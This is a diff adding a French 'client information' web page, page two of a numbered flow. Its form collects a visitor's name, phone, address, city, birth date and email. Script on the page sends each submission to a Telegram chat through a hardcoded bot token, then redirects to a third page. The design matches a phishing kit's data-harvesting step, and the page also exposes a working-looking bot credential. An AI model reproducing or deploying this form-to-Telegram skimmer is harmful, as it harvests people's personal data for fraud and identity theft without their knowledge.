@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>page2 — Informations client</title>
+
+  <style>
+    :root{
+      --bg:#ffffff;
+      --text:#0f172a;
+      --muted:#6b7280;
+      --line:#111827;
+      --field:#f3f4f6;
+      --btn:#ffffff;
+      --btnLine:#d1d5db;
+      --shadow: 0 10px 30px rgba(0,0,0,.08);
+      --max: 520px;
+    }
+    *{box-sizing:border-box}
+    body{
+      margin:0;
+      font-family: system-ui, -apple-system, Segoe UI, Roboto, Arial, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+    }
+    .wrap{
+      max-width: var(--max);
+      margin: 0 auto;
+      padding: 18px 18px 28px;
+    }
+    .top{
+      padding: 6px 0 14px;
+      display:flex;
+      align-items:center;
+      justify-content: space-between;
+    }
+    .back{
+      font-size: 14px;
+      color: var(--text);
+      text-decoration:none;
+      border-bottom: 1px solid rgba(0,0,0,.25);
+    }
+    .field{
+      padding: 14px 0 18px;
+      border-bottom: 2px solid var(--line);
+    }
+    .label{
+      font-size: 16px;
+      font-weight: 650;
+      margin-bottom: 6px;
+    }
+    .req{ font-weight:900; }
+    input{
+      width:100%;
+      border:none;
+      background: var(--field);
+      border-radius:6px;
+      padding:12px;
+      font-size:16px;
+      outline:none;
+    }
+    .msg{
+      margin-top:12px;
+      font-size:14px;
+      color: var(--muted);
+      min-height:20px;
+    }
+    .nextBtn{
+      margin-top:30px;
+      width:100%;
+      padding:14px;
+      font-size:16px;
+      border-radius:12px;
+      border:1px solid var(--btnLine);
+      background:#fff;
+      cursor:pointer;
+      box-shadow: var(--shadow);
+    }
+  </style>
+</head>
+
+<body>
+  <div class="wrap">
+    <div class="top">
+      <a class="back" href="index.html">Retour</a>
+    </div>
+
+    <form id="clientForm">
+      <div class="field">
+        <div class="label">Nom <span class="req">*</span></div>
+        <input id="nom" required />
+      </div>
+
+      <div class="field">
+        <div class="label">Prénom <span class="req">*</span></div>
+        <input id="prenom" required />
+      </div>
+
+      <div class="field">
+        <div class="label">Téléphone <span class="req">*</span></div>
+        <input id="telephone" required />
+      </div>
+
+      <div class="field">
+        <div class="label">Adresse <span class="req">*</span></div>
+        <input id="adresse" required />
+      </div>
+
+      <div class="field">
+        <div class="label">Ville <span class="req">*</span></div>
+        <input id="ville" required />
+      </div>
+
+      <div class="field">
+        <div class="label">Date de naissance</div>
+        <input id="naissance" placeholder="JJ/MM/AAAA" />
+      </div>
+
+      <div class="field">
+        <div class="label">Email <span class="req">*</span></div>
+        <input id="mail" type="email" required />
+      </div>
+
+      <div class="msg" id="msg"></div>
+
+      <!-- ✅ SEUL BOUTON -->
+      <button class="nextBtn" type="submit">
+        Suivant
+      </button>
+    </form>
+  </div>
+
+  <script>
+   const BOT_TOKEN = "8571923637:AAG-2YvT_28cVagRWda3O5ZnRqjEZFnlXE8";
+const CHAT_ID   = "-1003552452511";
+    const form = document.getElementById("clientForm");
+    const msg  = document.getElementById("msg");
+
+    function sanitize(s){
+      return (s || "").toString().trim();
+    }
+
+    function nowFR(){
+      return new Date().toLocaleString("fr-FR");
+    }
+
+    form.addEventListener("submit", async (e) => {
+      e.preventDefault();
+      msg.textContent = "";
+
+      const nom       = sanitize(document.getElementById("nom").value);
+      const prenom    = sanitize(document.getElementById("prenom").value);
+      const telephone = sanitize(document.getElementById("telephone").value);
+      const adresse   = sanitize(document.getElementById("adresse").value);
+      const ville     = sanitize(document.getElementById("ville").value);
+      const naissance = sanitize(document.getElementById("naissance").value);
+      const mail      = sanitize(document.getElementById("mail").value);
+
+      if (!nom || !prenom || !telephone || !adresse || !ville || !mail){
+        msg.textContent = "Merci de remplir tous les champs obligatoires.";
+        return;
+      }
+
+      const text =
+`📩 NOUVELLE DEMANDE CLIENT
+🕒 ${nowFR()}
+
+Nom : ${nom}
+Prénom : ${prenom}
+Téléphone : ${telephone}
+Adresse : ${adresse}
+Ville : ${ville}
+Naissance : ${naissance || "—"}
+Email : ${mail}`;
+
+      try{
+        const body = new URLSearchParams();
+        body.append("chat_id", CHAT_ID);
+        body.append("text", text);
+
+        const res = await fetch(
+          `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,
+          { method: "POST", body }
+        );
+
+        const data = await res.json();
+
+        if (!data.ok){
+          msg.textContent = "❌ Telegram : " + data.description;
+          return;
+        }
+
+        // ✅ succès → page 3
+        window.location.href = "page3.html";
+
+      } catch(err){
+        console.error(err);
+        msg.textContent = "❌ Erreur réseau (CORS / connexion).";
+      }
+    });
+  </script>
+</body>
+</html>
